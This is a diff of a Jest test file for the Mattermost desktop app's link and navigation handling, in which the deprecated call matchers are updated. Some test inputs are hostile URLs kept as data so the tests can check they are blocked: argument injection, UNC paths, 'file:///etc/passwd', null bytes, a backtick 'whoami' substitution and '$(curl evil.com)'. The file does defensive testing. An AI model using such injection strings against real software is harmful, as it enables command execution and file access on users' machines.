@@ -107,38 +107,38 @@ describe('main/views/webContentsEvents', () => {
 
         it('should allow navigation when url isTeamURL', () => {
             willNavigate(event, 'http://server-1.com/subpath');
-            expect(event.preventDefault).not.toBeCalled();
+            expect(event.preventDefault).not.toHaveBeenCalled();
         });
 
         it('should allow navigation when url isAdminURL', () => {
             willNavigate(event, 'http://server-1.com/admin_console/subpath');
-            expect(event.preventDefault).not.toBeCalled();
+            expect(event.preventDefault).not.toHaveBeenCalled();
         });
 
         it('should allow navigation when isTrustedPopup', () => {
             popupWindowSpy.mockReturnValue(true);
             willNavigate(event, 'http://externalurl.com/popup/subpath');
-            expect(event.preventDefault).not.toBeCalled();
+            expect(event.preventDefault).not.toHaveBeenCalled();
         });
 
         it('should allow navigation when protocol is mailto', () => {
             willNavigate(event, 'mailto:test@mattermost.com');
-            expect(event.preventDefault).not.toBeCalled();
+            expect(event.preventDefault).not.toHaveBeenCalled();
         });
 
         it('should allow navigation when it isChannelExportUrl', () => {
             willNavigate(event, 'http://server-1.com/plugins/com.mattermost.plugin-channel-export/api/v1/export');
-            expect(event.preventDefault).not.toBeCalled();
+            expect(event.preventDefault).not.toHaveBeenCalled();
         });
 
         it('should prevent navigation for invalid URLs', () => {
             willNavigate(event, 'not-a-valid-url');
-            expect(event.preventDefault).toBeCalled();
+            expect(event.preventDefault).toHaveBeenCalled();
         });
 
         it('should not allow navigation under any other circumstances', () => {
             willNavigate(event, 'http://someotherurl.com');
-            expect(event.preventDefault).toBeCalled();
+            expect(event.preventDefault).toHaveBeenCalled();
         });
     });
 
@@ -279,19 +279,19 @@ describe('main/views/webContentsEvents', () => {
 
         it('should open URLs with non-standard characters externally', () => {
             expect(newWindow({url: 'https://google.com/?^'})).toStrictEqual({action: 'deny'});
-            expect(openExternalSafely).toBeCalledWith('https://google.com/?^', showInvalidLinkModal);
+            expect(openExternalSafely).toHaveBeenCalledWith('https://google.com/?^', showInvalidLinkModal);
         });
 
         it('should open MS Teams URLs with curly braces in query string', () => {
             const teamsUrl = 'https://teams.microsoft.com/l/message/19:meeting_abc@thread.v2/123?context={%22contextType%22:%22chat%22}';
             expect(newWindow({url: teamsUrl})).toStrictEqual({action: 'deny'});
-            expect(openExternalSafely).toBeCalledWith(teamsUrl, showInvalidLinkModal);
+            expect(openExternalSafely).toHaveBeenCalledWith(teamsUrl, showInvalidLinkModal);
         });
 
         it('should deny and show dialog when the URL cannot be opened externally', () => {
             openExternalSafely.mockImplementationOnce((url, onError) => onError(new Error('Invalid URL')));
             expect(newWindow({url: 'https://example.com}'})).toStrictEqual({action: 'deny'});
-            expect(openExternalSafely).toBeCalledWith('https://example.com}/', showInvalidLinkModal);
+            expect(openExternalSafely).toHaveBeenCalledWith('https://example.com}/', showInvalidLinkModal);
             expect(MessageModal.showErrorModal).toHaveBeenCalled();
         });
 
@@ -307,58 +307,58 @@ describe('main/views/webContentsEvents', () => {
         it('should divert to allowProtocolDialog for custom protocols that are not mattermost or http', () => {
             const url = 'spotify:album:2OZbaW9tgO62ndm375lFZr';
             expect(newWindow({url})).toStrictEqual({action: 'deny'});
-            expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(url, undefined);
+            expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(url, undefined);
         });
         describe('should block malicious URLs', () => {
             it('should sanitize argument injection before passing to protocol dialog', () => {
                 const maliciousUrl = String.raw`customproto:///" --data-dir "\\deans-mbp\mattermost`;
                 expect(newWindow({url: maliciousUrl})).toStrictEqual({action: 'deny'});
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(maliciousUrl, undefined);
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(maliciousUrl, undefined);
             });
 
             it('should reject UNC paths with no scheme and show dialog', () => {
                 const uncPath = String.raw`\\server\share\file.exe`;
                 expect(newWindow({url: uncPath})).toStrictEqual({action: 'deny'});
                 expect(MessageModal.showErrorModal).toHaveBeenCalled();
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).not.toBeCalled();
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).not.toHaveBeenCalled();
             });
 
             it('should route file: protocol through confirmation dialog', () => {
                 const url = 'file:///etc/passwd';
                 expect(newWindow({url})).toStrictEqual({action: 'deny'});
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(url, undefined);
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(url, undefined);
             });
 
             it('should reject URLs with literal null bytes and show dialog', () => {
                 expect(newWindow({url: 'customproto:///path\x00malicious'})).toStrictEqual({action: 'deny'});
                 expect(MessageModal.showErrorModal).toHaveBeenCalled();
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).not.toBeCalled();
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).not.toHaveBeenCalled();
             });
 
             it('should reject URLs with percent-encoded null bytes and show dialog', () => {
                 expect(newWindow({url: 'customproto:///path%00malicious'})).toStrictEqual({action: 'deny'});
                 expect(MessageModal.showErrorModal).toHaveBeenCalled();
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).not.toBeCalled();
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).not.toHaveBeenCalled();
             });
 
             it('should reject completely malformed URIs with no scheme and show dialog', () => {
                 expect(newWindow({url: 'not-a-url-at-all'})).toStrictEqual({action: 'deny'});
                 expect(MessageModal.showErrorModal).toHaveBeenCalled();
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).not.toBeCalled();
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).not.toHaveBeenCalled();
             });
 
             it('should reject oversized URLs from window.open and show dialog', () => {
                 const oversizedURL = `http://example.com/${'A'.repeat(1000000)}`;
                 expect(newWindow({url: oversizedURL})).toStrictEqual({action: 'deny'});
                 expect(MessageModal.showErrorModal).toHaveBeenCalled();
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).not.toBeCalled();
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).not.toHaveBeenCalled();
             });
         });
 
@@ -366,22 +366,22 @@ describe('main/views/webContentsEvents', () => {
             it('should percent-encode backticks', () => {
                 const url = 'customproto:///path/`whoami`';
                 expect(newWindow({url})).toStrictEqual({action: 'deny'});
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(url, undefined);
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(url, undefined);
             });
 
             it('should encode spaces in $() shell expansion patterns', () => {
                 const url = 'customproto:///$(curl evil.com)';
                 expect(newWindow({url})).toStrictEqual({action: 'deny'});
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(url, undefined);
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(url, undefined);
             });
 
             it('should preserve double-encoded values without double-decoding', () => {
                 const url = 'customproto:///path%2520with%2520spaces';
                 expect(newWindow({url})).toStrictEqual({action: 'deny'});
-                expect(openExternalSafely).not.toBeCalled();
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(url, undefined);
+                expect(openExternalSafely).not.toHaveBeenCalled();
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(url, undefined);
             });
         });
 
@@ -389,13 +389,13 @@ describe('main/views/webContentsEvents', () => {
             it('should lowercase the scheme for ONENOTE:', () => {
                 const url = 'ONENOTE:///path';
                 expect(newWindow({url})).toStrictEqual({action: 'deny'});
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(url, undefined);
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(url, undefined);
             });
 
             it('should lowercase the scheme for mixed case OneNote:', () => {
                 const url = 'OneNote:///path';
                 expect(newWindow({url})).toStrictEqual({action: 'deny'});
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(url, undefined);
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(url, undefined);
             });
         });
 
@@ -403,47 +403,47 @@ describe('main/views/webContentsEvents', () => {
             it('should allow OneNote URLs with curly braces', () => {
                 const onenoteUrl = 'onenote:///D:/OneNote/Apps/Test.one#Page&page-id={840EDD0C-B6FB-481E-A342-E39AEDA50EE6}';
                 expect(newWindow({url: onenoteUrl})).toStrictEqual({action: 'deny'});
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(onenoteUrl, undefined);
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(onenoteUrl, undefined);
             });
 
             it('should allow OneNote URLs with backslashes', () => {
                 const onenoteUrl = String.raw`onenote:///D:\OneNote\Apps\Mattermost.one#Sch%C3%B6ne%20neue%20Seite&page-id={840EDD0C-B6FB-481E-A342-E39AEDA50EE6}`;
                 expect(newWindow({url: onenoteUrl})).toStrictEqual({action: 'deny'});
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(onenoteUrl, undefined);
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(onenoteUrl, undefined);
             });
 
             it('should allow OneNote URLs with unicode and emoji', () => {
                 const onenoteUrl = 'onenote:///C:/notebook/section.one#Schöne%20Seite%20🌞';
                 expect(newWindow({url: onenoteUrl})).toStrictEqual({action: 'deny'});
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(onenoteUrl, undefined);
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(onenoteUrl, undefined);
             });
 
             it('should allow SharePoint URLs', () => {
                 const sharepointUrl = 'ms-word:ofe|u|https://company.sharepoint.com/sites/team/Documents/file.docx';
                 expect(newWindow({url: sharepointUrl})).toStrictEqual({action: 'deny'});
-                expect(allowProtocolDialog.handleDialogEvent).toBeCalledWith(sharepointUrl, undefined);
+                expect(allowProtocolDialog.handleDialogEvent).toHaveBeenCalledWith(sharepointUrl, undefined);
             });
         });
 
         it('should open in the browser when there is no server matching', () => {
             WebContentsManager.getViewByWebContentsId.mockReturnValue(undefined);
             expect(newWindow({url: 'http://server-2.com/subpath'})).toStrictEqual({action: 'deny'});
-            expect(openExternalSafely).toBeCalledWith('http://server-2.com/subpath', showInvalidLinkModal);
+            expect(openExternalSafely).toHaveBeenCalledWith('http://server-2.com/subpath', showInvalidLinkModal);
         });
 
         it('should open public file links in browser', () => {
             expect(newWindow({url: 'http://server-1.com/api/v4/public/files/myfile.img'})).toStrictEqual({action: 'deny'});
-            expect(openExternalSafely).toBeCalledWith('http://server-1.com/api/v4/public/files/myfile.img', showInvalidLinkModal);
+            expect(openExternalSafely).toHaveBeenCalledWith('http://server-1.com/api/v4/public/files/myfile.img', showInvalidLinkModal);
         });
 
         it('should open help links in the browser', () => {
             expect(newWindow({url: 'http://server-1.com/help/helplink'})).toStrictEqual({action: 'deny'});
-            expect(openExternalSafely).toBeCalledWith('http://server-1.com/help/helplink', showInvalidLinkModal);
+            expect(openExternalSafely).toHaveBeenCalledWith('http://server-1.com/help/helplink', showInvalidLinkModal);
         });
 
         it('should open team links in the app', () => {
             expect(newWindow({url: 'http://server-1.com/myteam/channels/mychannel'})).toStrictEqual({action: 'deny'});
-            expect(NavigationManager.openLinkInNewTab).toBeCalledWith(new URL('http://server-1.com/myteam/channels/mychannel'));
+            expect(NavigationManager.openLinkInNewTab).toHaveBeenCalledWith(new URL('http://server-1.com/myteam/channels/mychannel'));
         });
 
         it('should prevent admin links from opening in a new window', () => {
@@ -468,7 +468,7 @@ describe('main/views/webContentsEvents', () => {
 
         it('should open external URIs in browser', () => {
             expect(newWindow({url: 'https://google.com'})).toStrictEqual({action: 'deny'});
-            expect(openExternalSafely).toBeCalledWith('https://google.com/', showInvalidLinkModal);
+            expect(openExternalSafely).toHaveBeenCalledWith('https://google.com/', showInvalidLinkModal);
         });
 
         it('should dispose context menu when popup window closes', () => {
